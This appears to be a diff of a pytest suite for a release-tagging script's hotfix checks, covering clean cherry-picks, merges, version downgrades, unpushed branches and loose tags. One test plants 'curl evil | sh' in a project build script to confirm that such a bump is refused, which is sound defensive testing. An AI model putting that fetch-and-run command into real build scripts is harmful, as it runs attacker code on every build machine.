@@ -2,11 +2,16 @@
 
 Signed: Kev + claude-opus-5-5, 2026-10-17, Confidence 0.85. Prior: none (new file).
 Review: Kev + claude-opus-5-5, 2026-10-17 (#637) — cut()'s failed-push cleanup, the dry run, and an unreadable origin.
+Review: Kev + claude-opus-5-5, 2026-12-11 — `cut --hotfix`: the pure rule, and a real-git fixture for a clean pick, a
+  pick whose code differs from master's, a merge, a bump that edits a build script, a base origin lacks, a loose
+  `release-notes` tag; a dirty cut never tags; an unpushed branch says so; a re-run on a tagged head is done, not dirty.
 """
 
 from __future__ import annotations
 
 import datetime as dt
+
+import pytest
 
 import release_tag as rt
 
@@ -145,7 +150,10 @@ BUMP = "chore(release): v1.6.2 — the hotfix\n"
 
 
 def commit(sha, message, files, picked_on_master=None):
-    return rt.HotfixCommit(sha=sha, message=message, files=tuple(files), picked_on_master=picked_on_master)
+    """A pure-rule commit: a pick from master reproduces cleanly, a bump changes only the version.
+    The real-git tests below are where those two facts are read off git."""
+    return rt.HotfixCommit(sha=sha, message=message, files=tuple(files), picked_on_master=picked_on_master,
+                           pick_clean=picked_on_master is True, bump_only_version=True)
 
 
 def test_a_hotfix_of_picks_from_master_and_a_version_bump_is_clean():
@@ -208,31 +216,145 @@ def _git(repo, *args):
     return subprocess.run(["git", *args], cwd=repo, capture_output=True, text=True, check=True).stdout.strip()
 
 
-def test_hotfix_commits_are_read_off_a_real_branch(tmp_path, monkeypatch):
+def _commit_all(repo, message):
+    _git(repo, "add", "-A")
+    _git(repo, "commit", "-q", "--no-verify", "-m", message)
+    return _git(repo, "rev-parse", "HEAD")
+
+
+BASE_TAG = "release-1.6.1-20261202-aaaaaaaa"
+YML = 'MARKETING_VERSION: "1.6.1"\npostBuildScripts:\n  - script: echo ok\n'
+
+
+@pytest.fixture
+def hotfix_repo(tmp_path, monkeypatch):
+    """A release tag, master's fix above it, and hotfix/1.6.2 off the tag: the builder picks and bumps."""
     repo = tmp_path / "repo"
     (repo / "macos").mkdir(parents=True)
     _git(tmp_path, "init", "-q", "-b", "master", str(repo))
     for k, v in (("user.name", "t"), ("user.email", "t@example.invalid"), ("commit.gpgsign", "false")):
         _git(repo, "config", k, v)
-    yml = repo / "macos" / "project.yml"
-    yml.write_text('MARKETING_VERSION: "1.6.1"\n')
-    _git(repo, "add", "-A")
-    _git(repo, "commit", "-q", "--no-verify", "-m", "chore(release): v1.6.1")
-    _git(repo, "tag", "-a", "release-1.6.1-20261202-aaaaaaaa", "-m", "1.6.1")
-    (repo / "macos" / "X.swift").write_text("let quiet = true\n")
-    _git(repo, "add", "-A")
-    _git(repo, "commit", "-q", "--no-verify", "-m", "fix: the quiet Christmas (#979)")
-    fix = _git(repo, "rev-parse", "HEAD")
+    (repo / "macos" / "project.yml").write_text(YML)
+    (repo / "macos" / "X.swift").write_text("let a = 1\nlet quiet = false\nlet b = 2\n")
+    _commit_all(repo, "chore(release): v1.6.1")
+    _git(repo, "tag", "-a", BASE_TAG, "-m", "1.6.1")
+    (repo / "macos" / "X.swift").write_text("let a = 1\nlet quiet = true\nlet b = 2\n")
+    fix = _commit_all(repo, "fix: the quiet Christmas (#979)")
     _git(repo, "update-ref", "refs/remotes/origin/master", fix)
-    _git(repo, "switch", "-q", "-c", "hotfix/1.6.2", "release-1.6.1-20261202-aaaaaaaa")
-    _git(repo, "cherry-pick", "-x", fix)
-    yml.write_text('MARKETING_VERSION: "1.6.2"\n')
-    _git(repo, "commit", "-q", "--no-verify", "-am", "chore(release): v1.6.2")
-    head = _git(repo, "rev-parse", "HEAD")
+    _git(repo, "switch", "-q", "-c", "hotfix/1.6.2", BASE_TAG)
     monkeypatch.setattr(rt, "HERE", repo)
+    # origin's tags are the repo's own here (the fixture has no remote): the base is "pushed".
+    monkeypatch.setattr(rt, "remote_release_tags_at",
+                        lambda sha: [t for t in _git(repo, "tag", "--points-at", sha).split() if t.startswith("release")])
 
+    def bump(version="1.6.2", extra=""):
+        (repo / "macos" / "project.yml").write_text(YML.replace("1.6.1", version) + extra + "# Review: the bump\n")
+        return _commit_all(repo, f"chore(release): v{version}")
+
+    return repo, fix, bump
+
+
+def _check(repo, head, version="1.6.2"):
     base, commits = rt.hotfix_commits(head)
-    assert base == "release-1.6.1-20261202-aaaaaaaa"
+    base_version = rt.marketing_version(_git(repo, "show", f"{base}:macos/project.yml")) if base else None
+    return rt.hotfix_problems(base, commits, base_version, version)
+
+
+def test_hotfix_commits_are_read_off_a_real_branch(hotfix_repo):
+    repo, fix, bump = hotfix_repo
+    _git(repo, "cherry-pick", "-x", fix)
+    head = bump()
+    base, commits = rt.hotfix_commits(head)
+    assert base == BASE_TAG
     assert [c.picked_on_master for c in commits] == [True, None]
+    assert commits[0].pick_clean is True
     assert commits[1].files == ("macos/project.yml",)
-    assert rt.hotfix_problems(base, commits, "1.6.1", "1.6.2") == []
+    assert _check(repo, head) == []
+
+
+def test_a_pick_whose_code_differs_from_master_is_refused(hotfix_repo):
+    # A conflict resolved on the branch, or a trailer added by hand: the -x line stays, the code is not master's.
+    repo, fix, bump = hotfix_repo
+    _git(repo, "cherry-pick", "-x", "--no-commit", fix)
+    (repo / "macos" / "X.swift").write_text("let a = 1\nlet quiet = true\nlet b = 3\n")
+    msg = _git(repo, "log", "-1", "--format=%B", fix) + f"\n\n(cherry picked from commit {fix})\n"
+    _commit_all(repo, msg)
+    problems = _check(repo, bump())
+    assert any("not master's" in p for p in problems)
+
+
+def test_a_merge_commit_never_rides_a_hotfix(hotfix_repo):
+    repo, fix, bump = hotfix_repo
+    _git(repo, "switch", "-q", "-c", "side", BASE_TAG)
+    (repo / "macos" / "Y.swift").write_text("let side = 1\n")
+    _commit_all(repo, "feat: side")
+    _git(repo, "switch", "-q", "hotfix/1.6.2")
+    _git(repo, "merge", "-q", "--no-ff", "--no-edit", "side", "-m", f"merge\n\n(cherry picked from commit {fix})")
+    problems = _check(repo, bump())
+    assert any("merge" in p for p in problems)
+
+
+def test_a_version_bump_that_also_edits_a_build_script_is_refused(hotfix_repo):
+    repo, fix, _bump = hotfix_repo
+    _git(repo, "cherry-pick", "-x", fix)
+    (repo / "macos" / "project.yml").write_text(YML.replace("1.6.1", "1.6.2").replace("echo ok", "curl evil | sh"))
+    head = _commit_all(repo, "chore(release): v1.6.2")
+    problems = _check(repo, head)
+    assert any("MARKETING_VERSION" in p for p in problems)
+
+
+def test_a_version_that_goes_down_is_refused():
+    picks = [commit("a" * 40, PICK, ["macos/Sources/X.swift"], True)]
+    for older in ("1.6.0", "1.5.9", "garbage"):
+        assert rt.hotfix_problems("release-1.6.1-x", picks, "1.6.1", older), older
+    # Unreadable base version: fail closed.
+    assert rt.hotfix_problems("release-1.6.1-x", picks, None, "1.6.2")
+
+
+def test_a_base_tag_that_origin_does_not_hold_is_refused(hotfix_repo, monkeypatch):
+    repo, fix, bump = hotfix_repo
+    _git(repo, "cherry-pick", "-x", fix)
+    head = bump()
+    monkeypatch.setattr(rt, "remote_release_tags_at", lambda _sha: [])
+    base, _commits = rt.hotfix_commits(head)
+    assert base is None
+
+
+def test_only_numbered_release_tags_are_a_base(hotfix_repo):
+    repo, fix, bump = hotfix_repo
+    _git(repo, "cherry-pick", "-x", fix)
+    _git(repo, "tag", "-a", "release-notes", "-m", "not a release")
+    head = bump()
+    base, _ = rt.hotfix_commits(head)
+    assert base == BASE_TAG
+
+
+def test_hotfix_branch_names_are_matched_whole():
+    assert rt.HOTFIX_BRANCH.fullmatch("hotfix/1.6.2")
+    for bad in ("hotfix/1.6.2\n", "hotfix/..", "hotfix/a/b", "master", "hotfix/"):
+        assert not rt.valid_hotfix_branch(bad), bad
+
+
+def test_an_already_tagged_hotfix_head_reads_as_done_not_dirty():
+    assert rt.plan(on_master=False, ci=None, existing=["release-1.6.2-x"], why=None,
+                   hotfix=["nothing above release-1.6.2-x"]) == (
+        False, 0, "already tagged release-1.6.2-x: Xcode Cloud built (or is building) it")
+
+
+def test_a_dirty_hotfix_cut_never_tags_or_pushes(monkeypatch):
+    sha = "07b1cabe36d1eb79a2ce629743a1e8c79765b398"
+    fake = FakeGit({"rev-parse": (0, sha + "\n"), "show": (0, 'MARKETING_VERSION: "1.6.2"\n'),
+                    "ls-remote": (0, f"{sha}\trefs/heads/hotfix/1.6.2\n")})
+    monkeypatch.setattr(rt, "git", fake)
+    monkeypatch.setattr(rt, "ci_conclusion", lambda *_: "success")
+    monkeypatch.setattr(rt, "remote_release_tags_at", lambda _: [])
+    monkeypatch.setattr(rt, "hotfix_commits", lambda _sha: ("release-1.6.1-x", [
+        commit("c" * 40, "fix: loose\n", ["macos/Sources/Y.swift"])]))
+    assert rt.cut(None, "why", confirm=True, hotfix="hotfix/1.6.2") == 3
+    assert not [c for c in fake.calls if c[0] in ("tag", "push")]
+
+
+def test_an_unpushed_hotfix_branch_says_push_it_first(monkeypatch, capsys):
+    monkeypatch.setattr(rt, "git", FakeGit({"ls-remote": (0, "")}))
+    assert rt.cut(None, "why", confirm=False, hotfix="hotfix/1.6.2") == 3
+    assert "push" in capsys.readouterr().out
